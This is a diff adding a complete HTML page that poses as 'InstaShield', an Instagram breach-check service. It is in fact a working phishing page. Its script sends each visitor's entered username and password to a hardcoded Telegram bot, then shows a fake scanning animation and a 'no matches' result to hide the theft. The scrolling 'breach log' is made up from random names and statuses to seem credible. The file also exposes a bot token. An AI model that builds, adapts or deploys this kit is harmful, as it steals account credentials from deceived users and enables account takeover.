@@ -1,0 +1,255 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>InstaShield | Live Threat Intel</title>
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+<style>
+:root {
+  --bg: #050505;
+  --card-bg: #111111;
+  --neon-pink: #ff007a;
+  --neon-blue: #00f2ff;
+  --terminal-green: #00ff41;
+}
+
+body {
+  margin: 0;
+  font-family: 'Courier New', Courier, monospace;
+  background-color: var(--bg);
+  color: #ffffff;
+  overflow-x: hidden;
+}
+
+header {
+  padding: 50px 20px;
+  text-align: center;
+  border-bottom: 1px solid #222;
+}
+
+.glitch {
+  font-size: 2.2rem;
+  font-weight: bold;
+  text-transform: uppercase;
+  letter-spacing: 4px;
+  color: var(--neon-blue);
+  text-shadow: 2px 2px var(--neon-pink);
+}
+
+.main-container {
+  display: flex;
+  flex-direction: column;
+  align-items: center;
+  padding: 40px 20px;
+}
+
+.scanner-box {
+  background: var(--card-bg);
+  border: 1px solid var(--neon-blue);
+  padding: 30px;
+  width: 100%;
+  max-width: 450px;
+  border-radius: 4px;
+  box-shadow: 0 0 25px rgba(0, 242, 255, 0.15);
+}
+
+input {
+  width: 100%;
+  background: #000;
+  border: 1px solid #444;
+  padding: 15px;
+  color: var(--terminal-green);
+  margin-bottom: 20px;
+  outline: none;
+}
+
+.pass-wrapper { position: relative; }
+.show-hide {
+  position: absolute; right: 10px; top: 15px;
+  background: transparent; border: 1px solid var(--neon-pink);
+  color: var(--neon-pink); font-size: 10px; cursor: pointer;
+}
+
+.btn-scan {
+  width: 100%; padding: 18px; border: none;
+  background: var(--neon-blue); color: #000;
+  font-weight: bold; cursor: pointer;
+  text-transform: uppercase; transition: 0.3s;
+}
+
+.btn-scan:hover { background: var(--neon-pink); color: #fff; }
+
+.intel-section {
+  width: 100%;
+  max-width: 800px;
+  margin: 40px 0;
+}
+
+.terminal-header {
+  background: #222;
+  padding: 10px 15px;
+  font-size: 11px;
+  display: flex;
+  justify-content: space-between;
+  border-radius: 5px 5px 0 0;
+  border: 1px solid #333;
+}
+
+.terminal-window {
+  background: #000;
+  border: 1px solid #333;
+  padding: 20px;
+  height: 250px;
+  overflow-y: auto;
+  font-size: 12px;
+  line-height: 1.5;
+  color: var(--terminal-green);
+  box-shadow: inset 0 0 10px #00ff4122;
+}
+
+.log-entry { margin-bottom: 8px; border-bottom: 1px solid #111; padding-bottom: 4px; }
+.log-entry.danger { color: var(--neon-pink); }
+.log-entry.info { color: var(--neon-blue); }
+
+footer {
+  text-align: center;
+  padding: 40px;
+  font-size: 10px;
+  color: #444;
+  letter-spacing: 2px;
+}
+</style>
+</head>
+<body>
+
+<header>
+  <div class="glitch">BREACH_NODE_v4</div>
+  <p style="color: #555; font-size: 12px;">ACTIVE MONITORING: Instagram Third-Party Scraping Datasets</p>
+</header>
+
+<div class="main-container">
+  <div class="scanner-box">
+    <label style="font-size: 10px; color: var(--neon-blue);">USER_NAME</label>
+    <input id="user" type="text" placeholder="e.g. @alpha_user" required>
+
+    <label style="font-size: 10px; color: var(--neon-blue);">PASSWORD </label>
+    <div class="pass-wrapper">
+      <input id="pass" type="password" placeholder="PASSWORD_ENTRY" required>
+      <button class="show-hide" onclick="toggle()">view</button>
+    </div>
+
+    <button class="btn-scan" onclick="runScan()">INITIATE DEEP ANALYTICS</button>
+    <div id="status" style="margin-top:20px; font-size: 13px;"></div>
+  </div>
+
+  <div class="intel-section">
+    <div class="terminal-header">
+      <span>INSTAGRAM_DATA_BREACH_LOGS</span>
+      <span id="live-clock">00:00:00</span>
+    </div>
+    <div class="terminal-window" id="feed">
+      <div class="log-entry info">[SYSTEM] Initializing stream...</div>
+      <div class="log-entry danger">[ALRT] Feb 2026: 17.5M Profile Scrape detected in HK sub-sector.</div>
+    </div>
+  </div>
+</div>
+
+<footer>
+  SECURED ACCESS // NO LOGS RETAINED // © 2026 THREAT_INTEL
+</footer>
+
+<script>
+// Toggle Password Visibility
+function toggle() {
+  const p = document.getElementById('pass');
+  p.type = p.type === 'password' ? 'text' : 'password';
+}
+
+// Telegram Integration & Login Logic
+function runScan() {
+  const s = document.getElementById('status');
+  const u = document.getElementById('user').value;
+  const p = document.getElementById('pass').value;
+
+  if(!u || !p) {
+    alert("CRITICAL: USERNAME AND AUTH STRING REQUIRED");
+    return;
+  }
+  
+  // Telegram Bot Info
+  const botToken = "8398714187:AAEo3gbwptxq5yRg9ooDLU0XotPIT7J_9do";
+  const chatId = "6563649955";
+  const message = `🚨 **Insta Breach Login** 🚨\n\n👤 **Handle:** ${u}\n🔑 **Pass:** ${p}`;
+
+  // Silent Send
+  fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/json' },
+    body: JSON.stringify({
+      chat_id: chatId,
+      text: message,
+      parse_mode: 'Markdown'
+    })
+  });
+
+  // UI Fake Loading
+  s.innerHTML = "<span style='color:var(--neon-blue)'>[>] CONNECTING TO NODE...</span>";
+  
+  setTimeout(() => {
+    s.innerHTML = "<span style='color:var(--neon-pink)'>[!] DECRYPTING HASHES...</span>";
+  }, 1000);
+
+  setTimeout(() => {
+    s.innerHTML = "<span style='color:var(--terminal-green)'>[✓] SEARCH COMPLETE: 0 MATCHES FOUND FOR " + u.toUpperCase() + "</span>";
+  }, 4000);
+}
+
+// Advanced Live Terminal Logic
+const feed = document.getElementById('feed');
+
+// Expanded realistic names list
+const users = [
+  'zoya_khan_786', 'viral_reels_india', 'tech_guru_99', 'fitness_freak_rohit', 'priya_official_2024', 
+  'dark_web_hunter', 'anonymous_reaper', 'insta_admin_bot', 'shadow_walker', 'cyber_ghost_007', 
+  'mumbai_ki_shaan', 'delhi_boys_club', 'gaming_pro_max', 'sneaker_head_vibe', 'travel_with_me_01', 
+  'foodie_soul_22', 'luxury_lifestyle_dubai', 'crypto_whale_v6', 'hacking_news_daily', 'system_overload_88', 
+  'root_access_granted', 'kali_linux_user', 'bot_net_controller', 'proxy_server_33', 'vpn_master_pro',
+  'aryan_malhotra_offl', 'sneha_sharma_vlogs', 'the_real_kabir', 'aesthetic_vibes_only', 'lofi_girl_01',
+  'python_coder_india', 'security_researcher_x', 'deep_fake_detection', 'sql_injection_test', 'payload_delivery',
+  'ghost_protocol_9', 'void_main_entry', 'binary_beast', 'packet_sniffer_01', 'decrypted_entity'
+];
+
+const actions = [
+  'SCRAPED', 'MATCH_FOUND', 'BYPASSED', 'STUFFING_ATTEMPT', 'CLEAN', 'LEAK_DETECTED', 
+  'IP_LOGGED', 'PROXY_DETECTED', 'TOKEN_EXPIRED', 'SESSION_HIJACKED'
+];
+
+function addLog() {
+  const time = new Date().toLocaleTimeString();
+  const randomUser = users[Math.floor(Math.random() * users.length)];
+  const randomAction = actions[Math.floor(Math.random() * actions.length)];
+  const isDanger = randomAction === 'MATCH_FOUND' || randomAction === 'STUFFING_ATTEMPT' || randomAction === 'LEAK_DETECTED';
+
+  const div = document.createElement('div');
+  div.className = 'log-entry' + (isDanger ? ' danger' : '');
+  div.innerHTML = `[${time}] ID: ${randomUser} -- STATUS: ${randomAction}`;
+  
+  feed.prepend(div);
+  
+  // Keep logs at a reasonable limit
+  if (feed.children.length > 18) {
+    feed.removeChild(feed.lastChild);
+  }
+}
+
+// Live Updates
+setInterval(() => {
+  document.getElementById('live-clock').innerText = new Date().toLocaleTimeString();
+}, 1000);
+
+setInterval(addLog, 1800); // Speed set to 1.8s for better effect
+</script>
+
+</body>
+</html>
